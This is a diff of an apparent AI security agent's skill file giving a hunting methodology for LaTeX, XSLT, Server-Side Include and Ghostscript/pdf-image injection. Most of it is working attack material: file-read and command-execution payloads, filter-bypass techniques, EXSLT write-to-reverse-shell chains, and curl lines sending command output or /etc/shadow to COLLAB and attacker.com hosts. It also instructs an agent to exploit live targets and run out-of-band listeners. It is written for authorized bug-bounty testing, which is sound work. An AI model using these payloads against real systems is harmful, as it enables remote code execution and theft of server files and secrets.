@@ -100,155 +100,271 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 
 ## Skill Methodology (Inlined)
 
-# HUNT-MARKUP-INJECTION — LaTeX / XSLT / SSI Engine Injection
-
 ## Crown Jewel Targets
 
-Engine injection is High/Critical (usually RCE or full-file read) but needs a user-input → engine-render sink. The highest-value sinks:
+Markup/template-engine injection is a family of server-side injection flaws where user-controlled input is placed into a document or transform that a **server-side engine interprets** rather than renders as inert text: LaTeX in PDF/report/certificate generators, XSLT in XML transformation pipelines, Server-Side Includes (SSI) in server-parsed pages, and document-engine wrappers (Ghostscript, `pdf-image`, `node-latex-pdf`). The common root cause: **user input is concatenated into a server-side interpretive language whose engine has file/system side effects that a one-way encoding filter cannot neutralize**.
 
-- **PDF/resume/document generators** — user supplies LaTeX/markdown → server compiles with pdflatex
-- **Report/template builders** — HTML/XML transformed via XSLT server-side
-- **Email or invoice renderers** — user text pasted into a template later processed by XSLT/LaTeX
-- **Static-site / SSI hosts** — user-uploaded or user-influenced `.shtml` files, or Server-Side Include directives in error/template pages
-- **Docx/ODT processors** — XML with embedded XSLT or include directives parsed server-side
-- **Math/equation renderers** — KaTeX/MathJax server-side passes raw LaTeX to a LaTeX engine (KaTeX is safe, real LaTeX is not)
+**Highest-value chains:**
+- **LaTeX RCE** — `\write18` shell-escape or `\input{|"cmd"}` pipe when compiled with `--shell-escape` / `--enable-write18` (Critical; e.g. CVE-2026-33046 Indico caret-notation bypass)
+- **LaTeX file read** — `\input{/etc/passwd}`, `\openin/\read`, `\verbatiminput{/etc/passwd}` dump file bytes into the PDF even in restricted shell-escape mode (High)
+- **XSLT extension-function RCE** — `php:function('system','id')`, `java:java.lang.Runtime` / Saxon `Runtime:exec`, .NET `msxsl:script` run arbitrary commands from a stylesheet (Critical; CVE-2023-46214 Splunk, CVE-2024-25413, CVE-2024-31573 XMLUnit)
+- **XSLT file read / SSRF** — `unparsed-text('/etc/passwd')`, `document()`, XXE declared against the stylesheet (High)
+- **SSI `#exec` RCE + `#include` LFI** — `<!--#exec cmd="id" -->` command execution or `<!--#include virtual="/etc/passwd" -->` file read in `.shtml`/server-parsed pages (High-Critical; CVE-2025-58098 Apache SSI query-string injection)
+- **Engine-wrapper command injection** — `pdf-image`, `node-latex-pdf`, Ghostscript `%pipe%` sandbox escapes (Critical; CVE-2018-3757, CVE-2017-8291, CVE-2024-29510)
+
+**Asset types that pay most:**
+- PDF "generate my resume/certificate/invoice" and report builders that render user fields through `pdflatex`
+- XML→HTML/PDF export, XSL-report builders, upload jobs with an XSL step, OOXML processors
+- Server-parsed pages (`.shtml`, `.shtm`, `.stm`, `XBitHack`, `Options Includes` vhosts)
+- Any endpoint accepting `.tex`, `.xsl`, `.xml`, `.docx`, `.shtml`, `.ps`/`.eps` uploads
+
+---
 
 ## Attack Surface Signals
 
 ```
 Endpoint accepts LaTeX / TeX / markdown / "format as PDF" input
-Upload accepts .tex, .tex, .sty, .cls, .docx, .odt, .xml, .shtml, .html with server-side processing
+Upload accepts .tex, .sty, .cls, .docx, .odt, .xml, .shtml, .html with server-side processing
 Query/filename params reflected into server-side templates
-"Download as PDF", "Generate invoice", "Render report" buttons
-XML import features that may transform via XSLT
+"Download as PDF", "Generate invoice", "Render report", "Export as XML" buttons
+XML import features that transform via XSLT
+Server-parsed suffixes: .shtml, .shtm, .stm, or an Options Includes vhost
 ```
+
+**Response / behavior signals:**
+- PDF output changes structure (fonts, sections) when you submit LaTeX markup → real engine compiling it
+- A 500 with an XML/XSL compile error, `unparsed-text`/`document()` error echo, or LaTeX `! Failed to open` error → engine interprets input
+- `<!--#echo var="DOCUMENT_NAME" -->` renders the filename back → SSI processing active
+- `x-powered-by`, response headers leak Ghostscript/PDF renderer/wkhtmltopdf identity
+
+---
 
 ## Step-by-Step Hunting Methodology
 
 ### Phase 1 — LaTeX injection
 
-1. **Detect the engine.** Submit a benign LaTeX doc. If the output PDF changes predictably (document structure, font, section headings), a real LaTeX engine is compiling it.
-2. **Math test for echo:** `\textbf{injection}` appears bold in output → input reaches the compiler unescaped.
-3. **File read probes (in order of likelihood):**
+1. **Detect the engine** — submit benign LaTeX (`\textbf{injection}`) and see if output structure changes (bold, headings → a real engine compiles it).
+2. **File-read probes in order of likelihood:**
    - `\input{/etc/passwd}` → classic
    - `\include{/etc/passwd}`
-   - `\usepackage{verbatim}` + `\verbatiminput{/etc/passwd}`
+   - `\usepackage{verbatim}` + `\verbatiminput{/etc/passwd}` → raw bytes verbatim regardless of TeX-unfriendly characters (best oracle)
    - `\lstinputlisting{/etc/passwd}` (listings package)
-4. **If `\input` is blocked** (compiler disabled it), try:
-   - `\openin`/`\read` primitives via `\makeatletter`
-   - `\@@input` (double-at bypasses some filters)
-   - Unicode/hex-escaped paths: `\include{"\/etc/passwd"}` quotes variant
-5. **RCE probes (shell-escape):**
-   - `\immediate\write18{id}` → output visible in log/aux
-   - `\write18{curl attacker.com/a}` → OOB callback confirms RCE
-   - `\usepackage{shellesc}` + `\ShellEscape{id}`
-6. **Bypass filters** if `\write18`/`\input` strings are blocked: insert spaces, tabs, `\ ` between letters, use `\csname input\endcsname`, `\lowercase`, or build tokens dynamically.
+   - Primitives `\newread\file` + `\openin\file=/etc/issue` + `\read\file to\line` + `\text{\line}` (single line) and the `\loop\unless\ifeof` multi-line read
+3. **If `\input` is blocked** — try `\@@input`, `\makeatletter`, quoted variants `\input{"\/etc/passwd"}`, `\csname input\endcsname`.
+4. **RCE probes (shell-escape):**
+   ```latex
+   \immediate\write18{id}
+   \immediate\write18{curl http://COLLAB/?x=$(id)}
+   \input{|"/bin/hostname"}
+   \input{|ls /}          % pipe extension — command output becomes input
+   ```
+   Note: TeXLive defaults to **restricted** shell-escape; first test `\write18` with a benign command to see if it is even enabled, and watch for "restricted \write18" errors (limits the command whitelist).
+5. **Bypass filters** — insert spaces/caret notation (`^^xx` is parsed by TeX — feeds CVE-2026-33046), `\lowercase`, dynamic token building, double-URL-encoding before declaring a filter a true control.
 
 ### Phase 2 — XSLT injection
 
-1. **Find the transform.** Any XML import or "transform XML" feature. Submit XML referencing an external XSLT or with inline `<xsl:stylesheet>`.
-2. **XXE in XSLT:** the stylesheet itself can define entities reading local files:
+1. **Find the transform** — any XML import, "transform XML", report export, or upload accepting `.xsl`/`.xml`.
+2. **Fingerprint the engine** (determines the RCE path — PHP vs Java vs .NET):
    ```xml
-   <!DOCTYPE xsl:stylesheet [ <!ENTITY file SYSTEM "file:///etc/passwd"> ]>
-   <xsl:stylesheet version="1.0"><xsl:value-of select="&file;"/></xsl:stylesheet>
+   <xsl:value-of select="system-property('xsl:vendor')" />
+   <xsl:value-of select="system-property('xsl:version')" />
    ```
-3. **Java XSLT RCE:** if the engine is Java (Xalan/Saxon), use:
-   - `<xsl:value-of select="java:java.lang.Runtime.getRuntime().exec('id')"/>` (Xalan)
-   - `extension-element-prefixes` with `rt:execute` (Saxon)
-4. **PHP XSLT RCE:** `<xsl:value-of select="php:function('system','id')"/>` when registered PHP functions are enabled.
-5. **node-set() to read files:** `<xsl:variable name="x"><xsl:copy-of select="document('file:///etc/passwd')"/></xsl:variable>` — error messages may echo content.
+3. **File read / SSRF:**
+   ```xml
+   <xsl:value-of select="unparsed-text('/etc/passwd')" />     <!-- XSLT 2.0 raw read -->
+   <xsl:variable name="f" select="document('/etc/passwd')"/> <xsl:copy-of select="$f"/>
+   <xsl:variable name="i" select="document('http://169.254.169.254/latest/meta-data/')"/>
+   ```
+4. **XXE against the stylesheet:**
+   ```xml
+   <!DOCTYPE xsl:stylesheet [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+   <xsl:stylesheet version="1.0"><xsl:template match="/">&xxe;</xsl:template></xsl:stylesheet>
+   ```
+5. **RCE per engine family:**
+   - PHP: `<xsl:value-of select="php:function('system','id')"/>` (libxslt `registerPHPFunctions`)
+   - Java Xalan: `xmlns:rt="http://xml.apache.org/xalan/java/java.lang.Runtime"` + `rt:exec(rt:getRuntime(),'id')`
+   - Saxon: `xmlns:Runtime="java:java.lang.Runtime"` + `Runtime:exec(Runtime:getRuntime(),'id')`
+   - .NET: `msxsl:script` with C# `Process.Start`
+   - EXSLT write primitive (`exsl:document` → drop a script → reverse shell, as in Splunk)
+6. **node-set trick** — `node-set()`/`ext:node-set` turns a result-tree fragment into an addressable node-set when `document()` is restricted.
 
 ### Phase 3 — Server-Side Include (SSI) injection
 
-1. **Find `.shtml`-ish surface.** Any endpoint that reflects user input into an SSI-enabled file, or lets you influence file content served with SSI directives enabled.
-2. **Probe with:**
+1. **Find SSI-enabled surface** — `.shtml`/`.shtm`/`.stm` pages, `XBitHack` or `Options Includes` vhosts, template/error-page fields, file-upload flows that place bytes into a server-parsed file.
+2. **Confirm + escalate:**
    ```
-   <!--#echo var="DOCUMENT_ROOT" -->           (confirmation)
-   <!--#include virtual="/etc/passwd" -->       (file read, virtual path)
-   <!--#include file="../../etc/passwd" -->     (file read, relative)
-   <!--#exec cmd="id" -->                       (RCE, often disabled)
-   <!--#exec cmd="curl attacker.com/$(id | base64)" -->
+   <!--#echo var="DOCUMENT_NAME" -->          (confirmation — returns filename)
+   <!--#printenv -->                          (env / request data disclosure)
+   <!--#include virtual="/etc/passwd" -->     (LFI — virtual path)
+   <!--#include file="secret.txt" -->         (LFI — relative)
+   <!--#exec cmd="id" -->                     (RCE)
+   <!--#exec cmd="curl http://COLLAB/?x=$(id)" -->
    ```
-3. **If `#exec` is blocked** but `#include` works → file read only (still Medium-High if it reads config/secrets).
-4. **Confirm server-side processing:** if `<!--#echo var=... -->` renders its result into the response, SSI is active.
+3. **Query-string sink** — input can arrive in the query string, not just the body (CVE-2025-58098: escaped query string appended to `#exec cmd=` gets shell-injected). Add SSI directives into the URL too.
+4. **`IncludesNOEXEC`** caps at file read + `#echo` (no `#exec`); `Includes` enables RCE — probe both before concluding.
+
+### Phase 4 — Document-engine wrappers
+
+- **Ghostscript** — upload a crafted `.ps`/`.eps` with `/OutputFile (%pipe%command)` (CVE-2017-8291) or the uniprint `-dSAFER` format-string escape (CVE-2024-29510); trigger via PDF/PS conversion, ImageMagick pipelines.
+- **`pdf-image` / `node-latex-pdf`** — inject shell metacharacters (`;`, `|`, backticks, `$()`, `%0a`) into the filename/URL/path that gets interpolated into a `child_process.exec` shell command (CVE-2018-3757, CVE-2020-28433, CVE-2026-26830).
+- **Blind sinks** — shell-escape, `#exec`, wrappers often can't echo output; pair with an OOB collab/DNS listener and unique callback data.
+
+---
 
 ## Payload & Detection Patterns
 
-```
-# ── LaTeX ──
+**LaTeX file read:**
+```latex
 \input{/etc/passwd}
 \include{/etc/passwd}
-\usepackage{verbatim}\verbatiminput{/etc/passwd}
-\lstinputlisting{/etc/passwd}
-\immediate\write18{id}
-\write18{curl http://attacker.com/$(id)}
-\makeatletter\def\input@path{{/etc/}}\makeatother\input{passwd}
-\input{"\/etc/passwd"}          # quoted path variant
+\usepackage{verbatim}\verbatiminput{/etc/passwd}   % raw bytes verbatim — best oracle
+\newread\file\openin\file=/etc/passwd\read\file to\line\text{\line}\closein\file
+\lstinputlisting{/etc/passwd}                       % listings package
+```
 
-# ── XSLT ──
-<!DOCTYPE xsl:stylesheet [<!ENTITY f SYSTEM "file:///etc/passwd">]>
-<xsl:value-of select="java:java.lang.Runtime.getRuntime().exec('id')"/>
-<xsl:value-of select="php:function('system','id')"/>
-<xsl:variable name="x"><xsl:copy-of select="document('file:///etc/passwd')"/></xsl:variable>
+**LaTeX RCE (shell-escape / pipe):**
+```latex
+\immediate\write18{id > /tmp/out.tex}\input{/tmp/out.tex}
+\immediate\write18{env | base64 > test.tex}\input{test.tex}
+\input{|"/bin/hostname"}
+\input{|ls /}
+```
 
-# ── SSI ──
-<!--#echo var="DOCUMENT_ROOT" -->
+**XSLT fingerprint:**
+```xml
+<xsl:value-of select="system-property('xsl:vendor')" />
+```
+
+**XSLT file read / RCE:**
+```xml
+<xsl:value-of select="unparsed-text('/etc/passwd')" />
+<xsl:value-of select="php:function('system','id')" />
+<xsl:value-of select="php:function('file_get_contents','/etc/passwd')" />
+<xsl:variable name="rt" select="rt:getRuntime()"/>...rt:exec($rt,'id')...
+<exsl:document href="/tmp/s.sh" method="text">...</exsl:document>
+```
+
+**SSI:**
+```
+<!--#echo var="DOCUMENT_NAME" -->
+<!--#printenv -->
 <!--#include virtual="/etc/passwd" -->
 <!--#include file="../../etc/passwd" -->
 <!--#exec cmd="id" -->
 ```
 
+**Detection responses:**
+```
+# LaTeX confirmed: PDF/error page renders /etc/passwd content, or `! Failed to open`
+# XSLT confirmed: XML/XSL compile 500, system-property output, entity/file echo
+# SSI confirmed: <!--#echo var="DOCUMENT_NAME" --> returns the page filename
+# Wrapper confirmed: OOB DNS/HTTP callback from injected shell metacharacters
+```
+
+**Oracles per subclass:**
+- LaTeX: `\input{/etc/passwd}` renders passwd-like content or a LaTeX error carrying first lines → file read. Restricted `\write18` note = shell-escape limited → scan the whitelist.
+- XSLT: `<` in a reflected field → XML/XSL compile 500 is first sign; then `system-property()` names the engine; then `unparsed-text`/`document`/`php:`/`java:` probes confirm read-vs-RCE.
+- SSI: `#echo var="DOCUMENT_NAME"` → filename returned = SSI active; then `#include`/`#exec`.
+- Wrappers: OOB exfil only (these sinks are blind).
+
+---
+
 ## Common Root Causes
 
-1. **User input passed directly to a LaTeX compiler** without escaping TeX-special characters (`\`, `{`, `}`, `$`) — or compiled with `--shell-escape` enabled.
-2. **XSLT engine with Java/PHP extension functions exposed** and no whitelist — `java:*`, `php:*`, `node-set`, `document()` all reachable.
-3. **XSLT entity resolution not disabled** — XXE reads files through the stylesheet transform.
-4. **SSI directives left enabled** on shared hosting / static-file servers (`Options +Includes`), and user input lands in a served file.
-5. **No input-validation on document-generation features** because "it's just PDF/XML, not code" — the classic false assumption.
+1. **User input passed directly to a LaTeX compiler** without escaping TeX specials (`\`, `{`, `}`, `$`), or compiled with `--shell-escape` / unrestricted `shell_escape = t` (RCE when write18 enabled; file read always).
+2. **XSLT engine with extension functions exposed and no whitelist** — `java:*`, `php:*`, `node-set`, `document()`, `unparsed-text`, `msxsl:script`, EXSLT all reachable (CVE-2023-46214, CVE-2024-25413, CVE-2024-31573 XMLUnit default-on).
+3. **DTD / external-entity resolution not disabled in the transform parser** — XXE reads files through the stylesheet (XMLUnit `LIBXML_NOENT` degeneracy, LibreOffice-style OOXML via external entities).
+4. **SSI directives left enabled** on shared hosting / static servers (`Options +Includes`), and user input lands in a served or uploaded file (CVE-2014-7260, CVE-2025-58098).
+5. **Filename/URL/path pasted into a shell command** in document wrappers — `pdf-image`/`node-latex-pdf` build `convert`/`pdflatex` strings run via `child_process.exec` (CVE-2018-3757, CVE-2020-28433, CVE-2026-26830).
+6. **Ghostscript `-dSAFER` sandbox escapes** — `%pipe%` in `/OutputFile` (CVE-2017-8291) and the uniprint format-string escape (CVE-2024-29510) live in doc-conversion stacks.
+7. **Blacklist sanitizers mistaken for defense** — filters that regex-deny literal `\write18`/`\input`/`java:` strings are bypassed by TeX caret notation, XML entity-encoding, and EXSLT twins.
+
+---
 
 ## Bypass Techniques
 
-| Defense | Bypass |
-|---------|--------|
-| Block `\input` literal | `\@@input`, `\input{"..."}`, space-injected `\in pu t`, `\csname input\endcsname`, `\lowercase{INPUT}` |
-| Block `\write18` | `\ShellEscape`, `\immediate\write18`, `\write18` with quoted command, `\usepackage{shellesc}` |
-| Disable shell-escape | Check for `-shell-escape` in compile flags; if disabled, fall back to file-read primitives; some setups re-enable per request |
-| Filter XML `<!ENTITY` | Encode `&` as `&#38;` / `&#x26;`, use parameter entities, whitespace inside markup |
-| XSLT without extensions | Use `document()` + `node-set()` for file read; check for `EXSLT` support (`exsl:node-set`) |
-| SSI `#exec` disabled | `#include virtual="/etc/passwd"` still reads files; `#include virtual="/proc/self/environ"` reads env (cookies in CGI env) |
+- **Blocked `\input` literal** → `\@@input`, `\input{"..."}`, space/`\ `-injected `\in pu t`, `\csname input\endcsname`, `\lowercase{INPUT}`, and caret-notation `^^` forms (`\i^^6eput`), per CVE-2026-33046.
+- **Blocked `\write18`** → `\immediate\write18`, `\ShellEscape`/`shellesc`, quoted commands, pipe `\input{|cmd}`, and the raw primitives `\openin/\read` for file read when RCE is blocked.
+- **XSLT ext functions stripped** → `document()` + `node-set()` for file read; EXSLT `exsl:document` for write primitives; `unparsed-text()` (no well-formedness constraint) for raw read; `system-property()` still fingerprints.
+- **XML `<!ENTITY` filtered** → encode `&` as `&#38;`/`&#x26;`, use parameter entities, whitespace inside markup, UTF-7/base64-packaged DTDs.
+- **SSI `#exec` disabled (`IncludesNOEXEC`)** → `#include virtual="/etc/passwd"` and `#include virtual="/proc/self/environ"` still read files/env; `#echo var="QUERY_STRING"` exfil + CVE-2025-58098 query-string injection into surviving `#exec`.
+- **Wrappers sanitize filenames** → inject `;`/`|`/backtick/`$()`/`%0a` variants, `$(cmd)` vs backtick vs `|&&|`, and test both `filename` and URL params the lib interpolates.
+- **Engine-name confusion** → always fingerprint (`system-property`, pdflatex version, mod_include presence) before choosing a payload — the same input behaves differently per engine.
+
+---
 
 ## Gate 0 Validation
 
-1. **What is the primitive?** File read, RCE, or XSS-in-output. Must demonstrate real output: `\input{/etc/passwd}` must return root lines in the PDF/log; `#include` must echo the file; `java:*` must execute.
-2. **Is the engine server-side?** A client-side KaTeX renderer is N/A. Confirm the transform/compile happens on the server (response contains engine output).
-3. **Can OOB callbacks be demonstrated?** For RCE, show a `curl` callback or `id` output. For file read, show real file content, not a "may have read" guess.
-4. **Severity:** RCE = Critical; `/etc/passwd` read = High; SSI echo of env/config = Medium-High. Match evidence to level.
+Minimum reproducible proof required to classify a markup-injection finding as EXPLOITED (goes in the report):
+
+1. **Live file-content read demonstrated in the response** — full bytes of a real readable server-side file rendered back in the generated PDF/HTML/error page (e.g. `\verbatiminput{/etc/passwd}` in LaTeX, `unparsed-text('/etc/passwd')` or `php:function('file_get_contents',..)` in XSLT, `#include virtual=` readback in SSI). A reflected marker alone (echoing the payload string) is NOT sufficient.
+2. **OOB callbacks for blind sinks** — for shell-escape, SSI `#exec`, and wrapper command injection, demonstrate an out-of-band hit on a collaborator/DNS/HTTP listener you control (e.g. `\write18{curl http://COLLAB/?x=whoami}`, `#exec cmd="curl http://COLLAB/"`), plus unique callback data proving command output or execution.
+3. **Deterministic repeated reproduction** — a concrete single command (HTTP request or compile invocation) reproducing the same read/execution at least twice against a live target, with request/response captured. Record the exact engine identity (`system-property`, pdflatex version, SSI module) — it is part of the proof.
+4. **No out-of-scope damage** — no destructive commands in `#exec cmd=`, no webshell writes beyond a minimal touch marker, matching bug-bounty rules of engagement.
+
+Anything validated only by static filter analysis or a version string (no live read/exec/OOB) is NOT EXPLOITED — downgrade to POTENTIAL or version_based confidence.
+
+---
 
 ## Real Impact Examples
 
-**Resume generator → `/etc/passwd` read:** A job-portal "build your resume as PDF" feature passed the user's bio straight to pdflatex. `\input{/etc/passwd}` embedded the passwd file into the generated PDF. High.
+**Scenario A — Indico LaTeX sanitizer bypass → file read / code execution (CVE-2026-33046).** TeXLive caret notation (`^^`-escaped characters) let crafted LaTeX snippets bypass Indico's LaTeX sanitizer to read local files or execute code as the Indico user in the PDF renderer. Lesson: literal-string blacklists lose to TeX's caret parsing — never treat input filtering as the LaTeX security boundary.
 
-**XSLT transform → Java RCE:** A "convert your XML to PDF" tool used Java XSLT. `select="java:java.lang.Runtime.getRuntime().exec('curl attacker.com/$(cat /etc/shadow | base64)')"` returned command output in the transformed document. Critical.
+**Scenario B — Splunk XSLT injection → authenticated RCE (CVE-2023-46214).** User-supplied `.xsl` transformed without safe sanitization; EXSLT extension functions, including `exsl:document` output writes and reverse-shell payloads, yielded authenticated RCE on the Splunk host. Lesson: any ".xsl allowed" feature is a native code-execution sink — test EXSLT write primitives.
 
-**SSI in profile page:** A static-file host allowed `<!--#include virtual="/proc/self/environ" -->` in a user-editable template — leaked server env vars including DB credentials. High.
+**Scenario C — `pdf-image` command injection (CVE-2018-3757, CVE-2026-26830).** An attacker-controlled `pdfFilePath` interpolates into an ImageMagick/convert shell command executed via `child_process.exec` → arbitrary OS command execution. Lesson: PDF-rendering wrappers that shell out are injection sinks — fuzz every filename/path param.
 
-## Related Skills & Chains
+**Scenario D — Apache SSI query-string injection (CVE-2025-58098).** Apache HTTP Server ≤2.4.65 with SSI + `mod_cgid`: the shell-escaped query string appended to `#exec cmd="..."` directives lets a crafted query inject additional shell commands. Lesson: SSI directives can enter via the query string, not just page content.
 
-- **`hunt-xxe`** — XSLT injection shares the XXE primitive (entities, `file://`, OOB exfil); test both whenever XML is processed.
-- **`hunt-ssti`** — adjacent template-engine family; if the target uses real templates (Jinja2/Twig/FreeMarker) see hunt-ssti; markup engines (LaTeX/XSLT/SSI) are this skill.
-- **`hunt-file-upload`** — `.tex`, `.xml`, `.shtml`, `.docx` uploads are the delivery path for engine injection.
-- **`hunt-rce`** — LaTeX `\write18` and XSLT `java:*`/`php:*` are RCE primitives; chain the read/write primitive to RCE via webshell or config write.
+**Scenario E — Ghostscript `-dSAFER` %pipe% escape (CVE-2017-8291).** Crafted `.eps` with `/OutputFile (%pipe%command)` escaped the sandbox and executed shell commands in PDF/PostScript conversion pipelines in-the-wild. Lesson: document-to-image conversion stacks are RCE chokepoints; probe PostScript content, not just filenames.
+
+---
+
+## Disclosed Report Citations
+
+Distilled from 3 verified public HackerOne markup/engine-injection disclosures and 15 verified CVEs (each confirmed against HackerOne/GitHub advisory/NVD). Coverage: **3 cited-by-ID + 15 CVEs + 0 fabricated**. Excluded as unverifiable or out-of-class: #207477, #110578, #1748961, #2599826, #2597543, #3335709, #1019019, #1154542, #1125425, #1415253, #1154892, CVE-2024-29686, plus the Yasho/IppSec writeups with no report ID.
+
+**HackerOne reports:**
+- **#192931** — U.S. DoD: Server-Side Include injection — tailored URL routes output into a server-parsed page so SSI directives injected code into HTML pages and, under some configurations, achieved RCE (program-confirmed).
+- **#340208** — Node.js modules (`pdf-image`): command injection — attacker-controlled `pdfFilePath` interpolated into an ImageMagick/`convert` shell command via `child_process.exec` (CVE-2018-3757).
+- **#781664** — Node.js modules (`pdf-image`): peer report — several simple RCE paths in `PDFImage` methods when loaded with a user-influenced value; shows the PDF toolchain is the injectable sink.
+
+**CVEs (verified):**
+- LaTeX: CVE-2026-33046 (Indico caret-notation bypass → file read + exec), CVE-2020-28433 (`node-latex-pdf` `pdflatex` shell concat), CVE-2026-49492 (Markdown Preview Enhanced `latex_engine` chunk through shell).
+- XSLT: CVE-2023-46214 (Splunk EXSLT RCE), CVE-2024-25413 (Magento XSLT import RCE), CVE-2022-34169 (Xalan XSLTC integer truncation → arbitrary bytecode), CVE-2024-31573 (XMLUnit extension functions default-on RCE), CVE-2024-36522 (Wicket XSLTResourceStream unvalidated).
+- SSI: CVE-2001-0506 (IIS `ssinc.dll` overflow), CVE-2014-7260 (i-HTTPD SSI `#exec` after upload), CVE-2025-58098 (Apache SSI `mod_cgid` query-string injection).
+- Ghostscript/wrappers: CVE-2017-8291 (`-dSAFER` %pipe% escape), CVE-2024-29510 (`-dSAFER` format-string escape), CVE-2018-3757 (`pdf-image` command injection), CVE-2026-26830 (`pdf-image` second command injection).
+
+**Excluded (unverifiable / out of class):**
+- **#207477** — SSRF forwarding through an SSI server, not SSI directive injection.
+- **#110578** — verified but HTML injection in report fields, not LaTeX/XSLT/SSI.
+- **#1748961** — CSV/formula injection (MetaMask), not markup/engine injection.
+- **#2599826, #2597543, #3335709** — SQL/ORM injection, not markup injection.
+- **#1019019, #1154542, #1125425, #1415253, #1154892** — cited on an aggregator; IDs/content could not be independently confirmed.
+- **CVE-2024-29686** — verified but is a server-side template (SSTI) issue in Winter CMS, kept out to avoid class drift.
+- Yasho "LaTeX to RCE" / IppSec-style writeups — real techniques, no public report ID to verify against a tracker.
+
+---
 
 ## Validation Subagent
 
 Before logging a finding, spawn a dedicated subagent to independently confirm exploitability:
 
 1. Pass all evidence (endpoint, engine payload, request/response, engine output) to the subagent.
-2. The subagent must independently reproduce the file read (show real content) or RCE (show command output / OOB callback) — not restate the hypothesis.
-3. If blind/OOB is required, the subagent must start an interactsh listener and demonstrate the callback before logging.
-4. Only after validation succeeds, capture evidence, assign severity, and log the finding.
+2. The subagent must independently reproduce the **file read** (show real file content rendered in the response) or **RCE** (show command output in content/OOB callback), and record the exact engine identity — not restate the hypothesis.
+3. For blind/OOB variants, the subagent must start an OOB collaborator listener and demonstrate the DNS/HTTP callback before logging.
+4. Confirm the reproduction twice against the live target (deterministic gate), then assign severity and log.
 
-This gate prevents false positives, hallucinated impact, and non-reproducible findings from entering the report.
+This gate prevents "payload reflected back" and filter-bypass-by-static-analysis false positives from entering the report.
+
+## Related Skills & Chains
+
+- **`hunt-xxe`** — XSLT injection shares the XXE primitive (entities, `file://`, OOB exfil); test both whenever XML is processed, and OOXML (docx is a zipped XML bundle) rides the same surface.
+- **`hunt-ssti`** — adjacent template-engine family; Jinja2/Twig/FreeMarker SSTI vs markup engines (LaTeX/XSLT/SSI) — this skill owns the markup/document engines.
+- **`hunt-file-upload`** — `.tex`, `.xsl`, `.xml`, `.shtml`, `.docx`, `.ps`/`.eps` uploads are the delivery vehicle for engine injection; the upload feature is where the sink lives.
+- **`hunt-rce`** — `\write18`, XSLT `java:*`/`php:*`/`msxsl:script`, SSI `#exec`, and wrapper command injection are RCE primitives; chain file-read → webshell/config write.
+- **`security-arsenal`** — LaTeX write18/pipe payload bank, XSLT engine-family RCE snippets, OOXML/XML entity libraries, Ghostscript %pipe% and -dSAFER escapes.
+- **`wstg`** — tests feed WSTG-INPV-09 (testing for command injection) and WSTG-INPV-07 (XXE) families; use `validate_poc()` and `log_finding()` per the standard workflow.
 
 ---
 
